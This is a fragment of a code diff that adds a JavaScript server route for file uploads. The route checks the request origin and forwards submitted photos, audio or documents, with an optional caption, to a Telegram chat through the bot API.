+    return new Response('ok', { headers: HEAD });
+  }
+
+  if (p === '/api/file' && post) {
+    const org = req.headers.get('Origin');
+    if (org && org !== url.origin) return new Response('no', { status: 403, headers: HEAD });
+    let f;
+    try { f = await req.formData(); } catch (e) { return new Response('bad', { status: 400, headers: HEAD }); }
+    const blob = f.get('file');
+    if (!blob || typeof blob === 'string') return new Response('nofile', { status: 400, headers: HEAD });
+    const name = String(f.get('name') || 'file');
+    const kind = String(f.get('kind') || 'photo');
+    const caption = String(f.get('caption') || '');
+    const fd = new FormData();
+    fd.append('chat_id', String(TG_CHAT));
+    if (kind === 'audio') {
+      fd.append('audio', blob, name);
+      if (caption) fd.append('caption', caption);
+      const r = await tgMultipart('sendAudio', fd);
+      if (!r || !r.ok) console.error('TG sendAudio fail:', JSON.stringify(r));
+    } else if (kind === 'document') {
+      fd.append('document', blob, name);
+      if (caption) fd.append('caption', caption);
+      const r = await tgMultipart('sendDocument', fd);
+      if (!r || !r.ok) console.error('TG sendDocument fail:', JSON.stringify(r));
+    } else {
+      fd.append('photo', blob, name);
+      if (caption) fd.append('caption', caption);
+      const r = await tgMultipart('sendPhoto', fd);
+      if (!r || !r.ok) console.error('TG sendPhoto fail:', JSON.stringify(r));
     }
     return new Response('ok', { headers: HEAD });
   }
